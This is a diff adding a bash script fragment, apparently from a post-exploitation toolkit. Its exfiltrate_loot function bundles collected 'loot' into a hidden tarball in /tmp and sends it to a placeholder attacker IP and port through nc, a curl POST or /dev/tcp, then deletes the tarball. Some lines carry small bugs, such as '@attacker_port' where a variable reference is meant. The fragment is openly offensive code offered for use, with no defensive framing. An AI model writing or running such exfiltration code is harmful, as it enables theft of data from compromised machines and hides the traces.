@@ -1,0 +1,30 @@
+#! /bin/bash
+
+write_log(){
+	local file=$1
+	local msg=$2
+	echo -e "[$ (date '+%H:%M:%S')] $msg" >>"$LOG_DIR/$file"
+}
+
+exfiltrate_loot(){
+	local attacker_ip="10.10.10.10" #Your IP Address"
+	local attacker_port="8080"
+	local loot_file="/tmp/.leap_final.tar.gz"
+
+	echo -e "\n[*] Packaging loot for exfil"
+	tar -czf "$loot_file" -C "$LOG_DIR" . 2>/dev/null
+
+	echo "[*] Attempting exfil to $attacker_ip:@attacker_port"
+
+	if command -v nc >/dev/null; then
+		nc -w 3 "$attacker_ip" "$attacker_port" < "$loot_file" >/dev/null 2>&1
+
+	elif command -v curl >/dev/null; then
+		curl -X POST --data-binary @"$loot_file" "http://$attacker_ip:$attacker_port/loot" >/dev/null 2>&1
+
+	else
+		cat "$loot_file" > /dev/tcp/"$attacker_ip"/"$attacker_port" 2>/dev/null
+	fi
+	rm "$loot_file" 2>/dev/null
+}
+
